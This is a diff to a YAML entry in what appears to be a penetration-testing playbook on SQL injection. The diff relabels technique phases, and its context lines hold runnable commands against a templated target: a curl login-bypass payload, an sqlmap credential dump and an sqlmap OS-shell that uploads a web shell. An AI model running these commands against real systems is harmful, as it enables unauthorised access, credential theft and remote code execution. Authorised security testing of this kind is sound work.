@@ -1,5 +1,6 @@
 id: sqli-sqlmap
 title: SQL Injection & SQLMap Exploitation
+kind: service
 category: web
 description: Methodology for SQL Injection vulnerabilities. Covers authentication bypasses, manual UNION column extraction, database fingerprinting, automated SQLMap dumping, and OS shells.
 triggers:
@@ -18,7 +19,7 @@ tags:
 techniques:
   - id: sqli-auth-bypass
     title: Authentication Form SQL Bypass
-    phase: exploitation
+    phase: foothold
     purpose: Bypass login authentication by injecting boolean tautology payloads into username/password parameters.
     commands:
       - cmd: curl -s -X POST -d "username=admin' OR 1=1-- -&password=foo" "{{TARGET_URL}}/login.php" -i
@@ -44,7 +45,7 @@ techniques:
       - https://portswigger.net/web-security/sql-injection
   - id: sqli-sqlmap-dump
     title: Automated Database Dump (SQLMap)
-    phase: exploitation
+    phase: foothold
     purpose: Use SQLMap to automatically enumerate DBMS databases, tables, and dump application user credentials.
     commands:
       - cmd: sqlmap -u "{{TARGET_URL}}/search.php?id=1" --batch --dbs --dump
@@ -57,7 +58,7 @@ techniques:
       - https://portswigger.net/web-security/sql-injection
   - id: sqli-os-shell
     title: SQLMap Interactive OS Shell Drop
-    phase: exploitation
+    phase: foothold
     purpose: Upload a web shell via SQL injection (INTO OUTFILE / xp_cmdshell) to obtain an interactive operating system shell.
     commands:
       - cmd: sqlmap -u "{{TARGET_URL}}/search.php?id=1" --os-shell --batch
